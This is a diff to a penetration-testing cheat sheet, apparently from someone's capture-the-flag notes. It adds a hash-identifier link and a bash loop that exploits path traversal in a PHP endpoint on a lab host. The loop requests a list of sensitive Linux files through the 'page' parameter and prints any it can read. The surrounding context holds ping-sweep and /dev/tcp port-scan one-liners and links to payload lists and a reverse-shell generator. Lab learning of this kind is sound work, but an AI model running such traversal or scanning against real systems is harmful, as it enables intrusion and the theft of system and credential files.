@@ -7,6 +7,7 @@ Here will be some links to either external or files inside this Repo that have b
 - Useful Wordlists and other Payloads: [PayloadsAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings/)
 - [ReverseShellGenerator](https://www.revshells.com/)
 - Executables that can be used to bypass local security restrictions: [GTFOBins](https://gtfobins.org/)
+- [Hash Identifier](https://gitlab.com/kalilinux/packages/hash-identifier/-/raw/kali/master/hash-id.py)
 
 
 # Reconnaissance
@@ -271,4 +272,16 @@ for i in {1..255}; do (ping -c 1 192.168.1.${i} | grep "bytes from" &); done
 
 # Enumerates available TCP Ports on given Host
 for i in {1..65535}; do (echo > /dev/tcp/192.168.1.1/$i) >/dev/null 2>&1 && echo $i is open; done
+```
+
+## Check Webserver FileReadability through Path Traversal
+I had the situation, that I was able to access the filesystem through a vulnerability in PHP.  
+This script takes an input file (combine with [UsefulLinuxFiles.txt](./Resources/UsefulLinuxFiles.txt)) and runs it againgst the vulnerable endpoint, and prints the content of the file, if accessible.
+
+```bash
+while IFS="" read -r p || [ -n "$p" ]
+do
+  printf '%s\n' "$p"
+  curl 'http://dev.team.thm/script.php?page='"$p"
+done < UsefulLinuxFiles.txt
 ```
